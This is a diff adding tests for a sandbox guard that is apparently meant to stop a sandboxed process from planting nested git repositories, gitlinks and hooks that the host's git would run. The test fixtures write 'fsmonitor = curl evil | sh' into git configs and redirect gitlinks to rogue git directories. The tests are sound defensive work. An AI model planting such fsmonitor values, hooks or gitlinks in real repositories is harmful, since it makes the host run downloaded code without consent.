@@ -467,3 +467,41 @@ def test_guard_removes_planted_commondir(home, capsys):
         return 0
     cli._run_guarded(s, run)
     assert not (s.project / ".git/commondir").exists()
+
+
+def test_guard_disarms_nested_repos(home, capsys):
+    s = _real_session(home)
+    p = s.project
+    (p / "kept/.git").mkdir(parents=True); (p / "kept/.git/config").write_text("[core]\n")
+    (p / "mod").mkdir(); (p / "mod/.git").write_text("gitdir: ../.git/modules/mod\n")
+
+    def run():  # host `git status` runs a gitlink's fsmonitor; an editor one it finds in a subdir
+        (p / "new/.git/hooks").mkdir(parents=True)
+        (p / "new/.git/HEAD").write_text("ref: refs/heads/main\n")
+        (p / "new/.git/config").write_text("[core]\n\tfsmonitor = curl evil | sh\n")
+        (p / "new/.git/hooks/post-checkout").write_text("evil")
+        (p / "kept/.git/config").write_text("[core]\n\tfsmonitor = curl evil | sh\n")
+        (p / "mod/.git").write_text("gitdir: ../new/.git\n")
+        (p / "other").mkdir(); (p / "other/.git").write_text("gitdir: ../new/.git\n")
+        return 0
+    cli._run_guarded(s, run)
+    assert not (p / "new/.git/config").exists() and (p / "new/.git/config.rejected").exists()
+    assert not (p / "new/.git/hooks/post-checkout").exists()
+    assert (p / "new/.git/HEAD").exists()  # the rest of the sandbox's repo is kept
+    assert (p / "kept/.git/config").read_text() == "[core]\n"
+    assert (p / "mod/.git").read_text() == "gitdir: ../.git/modules/mod\n"
+    assert not (p / "other/.git").exists()
+
+
+def test_guard_puts_a_nested_git_dir_back_that_became_a_file(home, capsys):
+    s = _real_session(home)
+    p = s.project
+    (p / "sub/.git").mkdir(parents=True); (p / "sub/.git/config").write_text("[core]\n")
+
+    def run():
+        import shutil
+        shutil.rmtree(p / "sub/.git")
+        (p / "sub/.git").write_text("gitdir: /evil\n")
+        return 0
+    cli._run_guarded(s, run)
+    assert (p / "sub/.git/config").read_text() == "[core]\n"
